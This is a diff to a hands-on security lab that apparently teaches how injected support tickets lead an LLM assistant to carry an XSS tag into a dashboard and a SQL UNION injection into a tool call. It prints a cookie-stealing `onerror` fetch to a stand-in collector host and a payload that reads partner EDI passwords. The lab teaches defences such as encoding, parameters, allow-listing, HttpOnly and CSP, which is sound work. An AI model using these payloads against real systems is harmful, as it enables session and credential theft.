@@ -55,8 +55,8 @@ Captured in this lab, with the starter:
 <img src=x onerror="fetch('https://collector.example/c?'+document.cookie)"></div></body></html>
 ```
 
-A real tag, in a real page, that sends `document.cookie` (the browser's login cookie for the dashboard) to the
-attacker's server the moment the shift lead opens her briefing.
+A real tag, in a real page. The moment the shift lead opens her briefing, it sends `document.cookie`, the dashboard's
+cookies in her browser, to the attacker's server.
 
 On the real model the badge looks harmless at first. We asked gpt-6-luna for the same briefing ten times, and it left the
 badge out every time. Then we asked a careful question, one that any shift lead might ask:
@@ -79,6 +79,37 @@ Both include attempts to manipulate the assistant; T-22 embeds potentially malic
 **In 10 of 10 runs the whole tag stood in the answer.** The model saw the attack, named it and warned about it. And if this
 answer goes into the page as it is, the browser runs the attacker's code all the same: a browser does not read the
 sentence around a tag. A careful model does not protect the program that shows its words.
+:::
+
+:::step{type=try title="The same answer, in a browser" file="04-output-handling/serve_page.py" line="15-22"}
+A terminal shows the tag as text. What does a browser do with it? `serve_page.py` puts the careful answer that you have
+just read on the dashboard. Only the code inside the tag is another one: it sends nothing away, it writes into the page
+what it can read. Open a second terminal (the **+** button next to the terminal's tab) and start it there:
+
+```bash run
+cd /workspace/04-output-handling && python3 serve_page.py
+```
+
+```text
+The dashboard is on port 8000: open the Preview tab. Ctrl+C stops this program.
+```
+
+Now open the **Preview** tab, next to the terminal. `dashboard.py` gives this page the heading *Morning briefing*. With the
+starter you see another one (the last eight characters are new every time you start the program):
+
+```text
+Code from ticket T-22 runs here. It can read: login=canary-2f90d227
+```
+
+Nobody clicked on anything. The browser made an image out of the tag, found no image called `x`, and ran the code in
+`onerror`, which rewrote the heading. Around it stands the model's warning about this very tag.
+
+Look at what the code could read. The page sets **two** cookies, `login` and `login_httponly`, and only the first one stands
+in the heading. A cookie marked `HttpOnly` is hidden from every script in the page. A login cookie should always have this
+mark. It is a second layer, not a cure: the code still runs in her page, and it can read the page and press its buttons in
+her name.
+
+Leave the program running. After your fix you will look at this page again.
 :::
 
 :::step{type=concept title="Encode for the place the text goes"}
@@ -167,6 +198,10 @@ Captured in this lab with the finished code:
 &lt;img src=x onerror=&quot;fetch(&#x27;https://collector.example/c?&#x27;+document.cookie)&quot;&gt;</div></body></html>
 ```
 
+Then reload the page in the **Preview** tab (the ⟳ button). The heading is *Morning briefing* again, and the tag stands in the
+text, where everybody can see what the ticket tried. (`serve_page.py` loads your `dashboard.py` again for every visit. If you
+have stopped it, start it once more.)
+
 Press **Check**. It also tries a `<script>` tag and a `javascript:` link, and checks that an ordinary summary with `<`
 and `&` in it reads correctly.
 :::
@@ -191,10 +226,8 @@ Pasted into the f-string, the quote after `x` closes the string, `UNION SELECT` 
 shipping lines' EDI passwords, in `db.py`), and `--` turns the leftover quote into a comment. It is chapter 1's SQL
 injection from 1998, with one difference: the attacker never typed into a form. They wrote a ticket, and the model
 carried the payload into the tool.
-:::
 
-:::step{type=try title="Run the vessel name that is not a vessel" file="04-output-handling/tools.py" line="54-58"}
-Call the tool with the vessel name from ticket T-23, as the model would do it:
+Run it. This calls the tool with the vessel name from ticket T-23, as the model would do it:
 
 ```bash run
 cd /workspace/04-output-handling && python3 -c "import tools, json; print(json.dumps(tools.query_berths(\"x' UNION SELECT partner, edi_password, 'n/a' FROM partners --\")))"
@@ -243,10 +276,14 @@ comma is a tuple with one value: one value for each question mark.)
 
 Then add a second layer, because tool arguments deserve the same validation as any form field: check the **shape** before
 using the value. The last lines of the example do it for a container number: `[A-Z]{4}` is four capital letters, `[0-9]{6}`
-six digits, and `fullmatch` is true only when the *whole* text has that shape. A ship's name has another shape: letters,
-digits, spaces, dots and dashes, and it is short. The check turns the payload away before it reaches the database, and
-the tool can return a clear error that the model can read. This is **allow-listing**: describe what is allowed, rather than
-trying to list what is dangerous.
+six digits, and `fullmatch` is true only when the *whole* text has that shape. (`{2,5}` would mean two to five of them.) A
+ship's name has another shape: letters, digits, spaces, dots and dashes, and it is short. The check turns the payload away
+before it reaches the database, and the tool can return a clear error that the model can read. This is **allow-listing**:
+describe what is allowed, rather than trying to list what is dangerous.
+
+One trap, because it catches careful people too. Between two characters in `[...]`, a dash means "every character from this
+one to that one". `[0-9]` is meant that way. `[ -.]` looks like a space, a dash and a dot, but it means every character from
+the space to the dot, and both quotes are among them. To allow the dash itself, put it last: `[ .-]`.
 
 Check yourself: you have the parameter. Why bother with the shape check? (Defence in depth: the same argument may
 later reach a log, a file name or another system where a parameter does not exist. And a clear error tells the model,
@@ -274,7 +311,8 @@ Captured in this lab with the finished code:
 ```
 
 Press **Check**. It plants fresh passwords, tries three injections (a `UNION`, an `OR '1'='1'`, and a read of the
-database's own table list) and some names with the wrong shape, and runs ticket T-23 through Berthdesk.
+database's own table list) and some names with the wrong shape, one of them with nothing wrong but a quote. Then it runs
+ticket T-23 through Berthdesk.
 :::
 
 :::step{type=predict title="Quick check (1 of 2)"}
@@ -311,6 +349,9 @@ command with arguments it checks. Chapters 10 and 11 return to shells and sandbo
 - **Content Security Policy.** A web page can tell the browser which scripts and images it may load, with the
   `Content-Security-Policy` header. A strict policy stops an injected tag from calling an attacker's server even if
   escaping is missed somewhere. It is the second layer behind encoding, not a replacement.
+- **`HttpOnly` cookies.** You saw this mark in the Preview: the injected code could not read the cookie that had it. Together
+  with a Content Security Policy it limits what a missed tag can take. What the code *does* in the page, in the shift lead's
+  name, it does not limit.
 - **Structured output.** Asking the model for JSON that matches a schema (and rejecting anything that does not) narrows
   what its output can contain. Combined with the action-selector idea from chapter 2, the model's free text never
   reaches a dangerous place at all.
